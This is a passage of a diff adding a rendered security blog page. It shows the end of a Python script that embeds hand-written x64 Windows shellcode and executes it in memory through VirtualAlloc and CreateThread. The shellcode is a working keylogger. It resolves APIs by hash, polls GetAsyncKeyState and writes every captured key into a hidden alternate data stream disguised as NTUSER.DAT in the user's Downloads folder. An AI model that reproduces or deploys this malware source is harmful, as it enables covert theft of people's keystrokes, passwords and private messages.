+</span></span><span style="display:flex;"><span>	&#34;   mov r8, 0x3281940d8053070        ;&#34;             #   Sleep hash ***
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x38], rax           ;&#34;              #   Save Sleep address for later usage (rbp+30 belongs to threadstart address, so skippe dit)
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>    &#34;   mov r8, 0x45d228a13007f0c5        ;&#34;            #   GetLastError hash ***
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x40], rax           ;&#34;              #   Save GetLastError address for later usage
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   mov r8, 0x26032f11558be8d5        ;&#34;            #   GetCurrentProcess hash ***
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>	&#34;   call rax				       ;&#34;	            #   Call GetCurrentProcess
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x48], rax           ;&#34;              #   Save GetCurrentProcess handle for later usage
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>&#34; resolve_symbols_advapi32:              &#34;
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   xor rcx, rcx     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rcx                           ;&#34;  
+</span></span><span style="display:flex;"><span>	&#34;   push rcx                           ;&#34;           #   Needed for x64 stack alignment convention
+</span></span><span style="display:flex;"><span>    &#34;   mov rcx, 0xFFFFFFFF93939BD2                ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   neg rcx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rcx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov rcx, 0x3233697061766461		;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rcx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov rcx, rsp                       ;&#34;           #   advapi32.dll ***
+</span></span><span style="display:flex;"><span>    &#34;   sub rsp, 0x20    ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   call  [rbp+0x10]                   ;&#34;           #   call LoadLibraryA
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   mov rbx, rax           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   mov r8, 0xe5942e41738a78cd        ;&#34;            #   OpenProcessToken hash ***
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;            #   
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x50], rax           ;&#34;              #   Save OpenProcessToken address for later usage
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>&#34; resolve_symbols_userenv:              &#34;
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   xor rcx, rcx     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rcx                           ;&#34; 
+</span></span><span style="display:flex;"><span>    &#34;   mov rcx, 0xFFFFFFFFFF93939C                ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   neg rcx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rcx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov rcx, 0x2e766e6572657375		;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rcx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov rcx, rsp                       ;&#34;           #   userenv.dll ***
+</span></span><span style="display:flex;"><span>    &#34;   sub rsp, 0x20    ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   call  [rbp+0x10]                   ;&#34;           #   call LoadLibraryA
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   mov rbx, rax           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   mov r8, 0xfee6cec9c31b56ae        ;&#34;            #   ExpandEnvironmentStringsForUserA hash ***
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;            #   
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x58], rax           ;&#34;              #   Save ExpandEnvironmentStringsForUserA address for later usage
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>&#34; resolve_symbol_user32: &#34;
+</span></span><span style="display:flex;"><span>	&#34;   xor rcx, rcx     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rcx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov rcx, 0xFFFFFFFFFFFF9394          ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   neg rcx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rcx                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   mov rcx, 0x642e323372657375          ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rcx                           ;&#34;	
+</span></span><span style="display:flex;"><span>	&#34;   mov rcx, rsp                       ;&#34;           #   user32.dll
+</span></span><span style="display:flex;"><span>	&#34;   sub rsp, 0x20    ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   call  [rbp+0x10]                   ;&#34;           #   call LoadLibraryA
+</span></span><span style="display:flex;"><span>	&#34;   mov   rbx, rax                  ;&#34;              #   Move user32.dll base to EBX in order to resolve funtions from it
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   mov r8, 0xa61a25b1850a34c8        ;&#34;            #   GetAsyncKeyState hash ***
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x60], rax           ;&#34;              #   Save GetAsyncKeyState address for later usage 
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   mov r8, 0x67c2dd12e8a0887        ;&#34;             #   MapVirtualKeyA hash ***
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x68], rax           ;&#34;              #   Save MapVirtualKeyA address for later usage 
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>&#34; Obtain_Process_Token:              &#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov rcx,  [rbp+0x48]           ;&#34;               #   Current Process Handle
+</span></span><span style="display:flex;"><span>	&#34;   xor rdx, rdx     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov dl, 0xf                           ;&#34;        #   TOKEN_IMPERSONATE | TOKEN_QUERY | TOKEN_DUPLICATE Mask
+</span></span><span style="display:flex;"><span>	&#34;   lea r8, [rbp+0x70]                ;&#34;	        #   Token Handle
+</span></span><span style="display:flex;"><span>	&#34;   call qword ptr [rbp+0x50]       ;&#34;              #   Call OpenProcessToken
+</span></span><span style="display:flex;"><span>	&#34;   mov r8, [rbp+0x70]           ;&#34;                 #   Actual Token
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>&#34; Expand_Env_Var:              &#34;
+</span></span><span style="display:flex;"><span>	&#34;   xor rcx, rcx     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rcx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov rcx, r8           ;&#34;                        #   hToken
+</span></span><span style="display:flex;"><span>	&#34;   mov rdx, 0x41544144243a5441           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rdx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov rdx, 0x442e52455355544e           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rdx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov rdx, 0x5c7364616f6c6e77           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rdx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov rdx, 0x6f445c25454c4946           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rdx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov rdx, 0x4f52505245535525           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rdx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov rdx, rsp                       ;&#34;	        #   lpSrc
+</span></span><span style="display:flex;"><span>	&#34;   lea r8, [rbp+0x78]                 ;&#34;	        #   lpDest -&gt; to Log expanded string to
+</span></span><span style="display:flex;"><span>	&#34;   xor r9, r9     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov r9b, 0x4                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   shl r9, 0x4                          ;&#34;	        #   dwSize -&gt; Total size of the space to Log to; here 0x40bytes
+</span></span><span style="display:flex;"><span>	&#34;   sub rsp, 0x20    ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   call qword ptr [rbp+0x58]       ;&#34;              #   Call ExpandEnvironmentStringsForUserA
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>	&#34;   xor rcx, rcx     ;&#34;                 
+</span></span><span style="display:flex;"><span>	&#34;   lea rcx, [rbp+0x78]                       ;&#34;    #   lpFileName - %USERPROFILE%\Downloads\NTUSER.DAT:$DATA
+</span></span><span style="display:flex;"><span>	&#34;   xor rdx, rdx     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rdx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov rdx, 0xFFFFFFFFFFFFFFFB          ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   not rdx                           ;&#34;            #   dwDesiredAccess - 0x4 - FILE_APPEND_DATA
+</span></span><span style="display:flex;"><span>	&#34;   mov r8,  0xFFFFFFFFFFFFFFFC        ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   not r8                           ;&#34;             #   dwShareMode - 0x3 FILE_SHARE_READ|FILE_SHARE_Log
+</span></span><span style="display:flex;"><span>	&#34;   xor r8, r8     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   xor r9, r9     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push r9                           ;&#34;            #   hTemplateFile - 0x0
+</span></span><span style="display:flex;"><span>	&#34;   mov r9,  0xFFFFFFFFFFFFFFFD         ;&#34;          
+</span></span><span style="display:flex;"><span>	&#34;   not r9                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push r9                           ;&#34;            #   dwFlagsAndAttributes - 0x2 (FILE_ATTRIBUTE_HIDDEN)
+</span></span><span style="display:flex;"><span>	&#34;   sub r9,  0xFFFFFFFFFFFFFFFE         ;&#34;          #   ***equivalent of add 2
+</span></span><span style="display:flex;"><span>	&#34;   push r9                           ;&#34;            #   dwCreationDisposition - 0x4
+</span></span><span style="display:flex;"><span>	&#34;   add r9,  0xFFFFFFFFFFFFFFFC         ;&#34;          #   lpSecurityAttributes - 0x0
+</span></span><span style="display:flex;"><span>	&#34;   sub rsp, 0x20    ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   call  [rbp+0x18]                   ;&#34;           #   Call CreateFileA
+</span></span><span style="display:flex;"><span>	&#34;   cmp rax,  0xFFFFFFFFFFFFFFFF         ;&#34; 
+</span></span><span style="display:flex;"><span>	&#34;   jz Exit    ;&#34;		                            #   Exit if cant get a handle on file
+</span></span><span style="display:flex;"><span>	&#34;   mov [rbp-0x30], rax           ;&#34; 
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>&#34; Pre:              &#34;
+</span></span><span style="display:flex;"><span>	&#34;   xor r14, r14     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   xor r15, r15     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov rcx, 0xFFFFFFFFFFFFFF01  ;&#34;             
+</span></span><span style="display:flex;"><span>	&#34;   neg rcx               ;&#34;
+</span></span><span style="display:flex;"><span>&#34; Capture:              &#34;
+</span></span><span style="display:flex;"><span>	&#34;   dec rcx               ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov r14, rcx     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   jrcxz Pre    ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   call qword ptr [rbp+0x60]       ;&#34;              #   Call GetAsyncKeyState
+</span></span><span style="display:flex;"><span>	&#34;   mov rcx, r14     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   cmp rax, r15            ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   jz Capture    ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   xor rdx, rdx     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov dl, 0x2     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   call qword ptr [rbp+0x68]       ;&#34; 				#   Call MapVirtualKeyA
+</span></span><span style="display:flex;"><span>&#34; Log:              &#34;	
+</span></span><span style="display:flex;"><span>	&#34;   mov rcx, [rbp-0x30]     ;&#34; 			            #   File-ADS Handle
+</span></span><span style="display:flex;"><span>	&#34;   mov [rbp-0x38], rax   ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   lea rdx, [rbp-0x38]   ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   xor r8, r8     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   inc r8     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   lea r9, [rbp-0x40]     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push r15     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push r15     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   sub rsp, 0x20    ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   call qword ptr [rbp+0x20]       ;&#34; 				#   Call LogFile
+</span></span><span style="display:flex;"><span>	&#34;   cmp rax, r15            ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   jz Exit    ;&#34;									#   Exit If Failure on Log
+</span></span><span style="display:flex;"><span>	&#34;   mov [rbp-0x38], r15   ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov rcx, 0xFFFFFFFFFFFFFF4F ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   not rcx               ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   call qword ptr [rbp+0x38]       ;&#34; 				#   Call Sleep
+</span></span><span style="display:flex;"><span>	&#34;   mov rcx, r14     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   jmp Capture    ;&#34;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   call qword ptr [rbp+0x40]       ;&#34; 				#   call getlasterror. just put it here for if needed
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>&#34;Exit: &#34;	
+</span></span><span style="display:flex;"><span>	&#34;   xor rcx, rcx     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   call qword ptr [rbp+0x28] ;&#34; 					#   Call TerminateProcess
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>kernel32 = ctypes.windll.kernel32
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>kernel32.VirtualAlloc.restype = ctypes.c_void_p
+</span></span><span style="display:flex;"><span>kernel32.VirtualAlloc.argtypes = (
+</span></span><span style="display:flex;"><span>    ctypes.c_void_p,
+</span></span><span style="display:flex;"><span>    ctypes.c_size_t,
+</span></span><span style="display:flex;"><span>    ctypes.c_ulong,
+</span></span><span style="display:flex;"><span>    ctypes.c_ulong,
+</span></span><span style="display:flex;"><span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>kernel32.RtlMoveMemory.restype = None
+</span></span><span style="display:flex;"><span>kernel32.RtlMoveMemory.argtypes = (
+</span></span><span style="display:flex;"><span>    ctypes.c_void_p,
+</span></span><span style="display:flex;"><span>    ctypes.c_void_p,
+</span></span><span style="display:flex;"><span>    ctypes.c_size_t,
+</span></span><span style="display:flex;"><span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>kernel32.CreateThread.restype = ctypes.c_void_p
+</span></span><span style="display:flex;"><span>kernel32.CreateThread.argtypes = (
+</span></span><span style="display:flex;"><span>    ctypes.c_void_p,
+</span></span><span style="display:flex;"><span>    ctypes.c_size_t,
+</span></span><span style="display:flex;"><span>    ctypes.c_void_p,
+</span></span><span style="display:flex;"><span>    ctypes.c_void_p,
+</span></span><span style="display:flex;"><span>    ctypes.c_ulong,
+</span></span><span style="display:flex;"><span>    ctypes.POINTER(ctypes.c_ulong),
+</span></span><span style="display:flex;"><span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>kernel32.WaitForSingleObject.argtypes = (
+</span></span><span style="display:flex;"><span>    ctypes.c_void_p,
+</span></span><span style="display:flex;"><span>    ctypes.c_ulong,
+</span></span><span style="display:flex;"><span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>            # Initialize engine in X86-32bit mode
+</span></span><span style="display:flex;"><span>ks = Ks(KS_ARCH_X86, KS_MODE_64)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>encoding, count = ks.asm(CODE)
+</span></span><span style="display:flex;"><span>print(&#34;Encoded %d instructions...&#34; % count)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>instructions = &#34;&#34;
+</span></span><span style="display:flex;"><span>for dec in encoding: 
+</span></span><span style="display:flex;"><span>    instructions += &#34;\\x{0:02x}&#34;.format(int(dec)).rstrip(&#34;\n&#34;)
+</span></span><span style="display:flex;"><span>  
+</span></span><span style="display:flex;"><span>print(&#34;Opcodes = (\&#34;&#34; + instructions + &#34;\&#34;)&#34;)
+</span></span><span style="display:flex;"><span>print (&#34;Total bytes:&#34;, len(instructions))
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>sh = b&#34;&#34;
+</span></span><span style="display:flex;"><span>for e in encoding:
+</span></span><span style="display:flex;"><span>    sh += struct.pack(&#34;B&#34;, e)
+</span></span><span style="display:flex;"><span>shellcode = bytearray(sh)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>leng = len(shellcode)*4
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>ptr = kernel32.VirtualAlloc(None,
+</span></span><span style="display:flex;"><span>                            leng,
+</span></span><span style="display:flex;"><span>                            0x3000,
+</span></span><span style="display:flex;"><span>                            0x40)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>buf = (ctypes.c_char * len(shellcode)).from_buffer(shellcode)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>ctypes.windll.kernel32.RtlMoveMemory(ctypes.c_void_p(ptr),
+</span></span><span style="display:flex;"><span>                                     buf,
+</span></span><span style="display:flex;"><span>                                     ctypes.c_size_t(len(shellcode)))
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>print(&#34;Shellcode located at address %s&#34; % hex(ptr))
+</span></span><span style="display:flex;"><span>input(&#34;...ENTER TO EXECUTE SHELLCODE...&#34;)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>ht = kernel32.CreateThread(None,
+</span></span><span style="display:flex;"><span>    0,
+</span></span><span style="display:flex;"><span>    ctypes.c_void_p(ptr),
+</span></span><span style="display:flex;"><span>    None,
+</span></span><span style="display:flex;"><span>    0,
+</span></span><span style="display:flex;"><span>    ctypes.byref(ctypes.c_ulong(0)))
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>ctypes.windll.kernel32.WaitForSingleObject(ctypes.c_void_p(ht), ctypes.c_ulong(-1))</span></span></code></pre></div>
+
+        
+        
+    </div>
+    
+</div>
+
+
+  
+  <hr>
+<div class="footer">
+    
+	    
+            <a class="previous-post" href="http://localhost:1313/posts/win-kernel-debug-on-mac/?ref=footer"><span style="font-weight:bold;">« Previous</span><br>Windows Kernel Debugging on a MacBook</a>
+        
+	    
+    
+</div>
+
+  
+</div>
+            </main>
+            
+  
+    <div class="article-toc ">
+    <div class="toc-wrapper">
+      <h4 id="contents"></h4>
+      <nav id="TableOfContents">
+  <ul>
+    <li><a href="#prologue">Prologue</a></li>
+    <li><a href="#preliminaries">Preliminaries</a></li>
+    <li><a href="#accessible-interfaces-and-permissions">Accessible Interfaces and Permissions</a></li>
+    <li><a href="#dispatch-handler">Dispatch Handler</a></li>
+    <li><a href="#sub_110f8">SUB_110F8</a></li>
+    <li><a href="#a-quick-word-on-ioctl-code">A QUICK WORD ON IOCTL CODE</a>
+      <ul>
+        <li><a href="#anchor-point">ANCHOR POINT</a></li>
+      </ul>
+    </li>
+    <li><a href="#ioctl-0x22a000">IOCTL 0x22A000</a>
+      <ul>
+        <li><a href="#analysis">Analysis:</a></li>
+      </ul>
+    </li>
+    <li><a href="#ioctl-0x22a004">IOCTL 0x22A004</a>
+      <ul>
+        <li><a href="#analysis-1">Analysis:</a></li>
+      </ul>
+    </li>
+    <li><a href="#ioctl-0x22604e">IOCTL 0x22604E</a>
+      <ul>
+        <li><a href="#analysis-2">Analysis:</a></li>
+      </ul>
+    </li>
+    <li><a href="#ioctl-0x22a051">IOCTL 0x22A051</a>
+      <ul>
+        <li><a href="#analysis-3">Analysis</a></li>
+      </ul>
+    </li>
+    <li><a href="#epilogue">Epilogue</a></li>
+  </ul>
+</nav>
+    </div>
+</div>
+
+  
+
+        </div>
+    </body>
+</html>
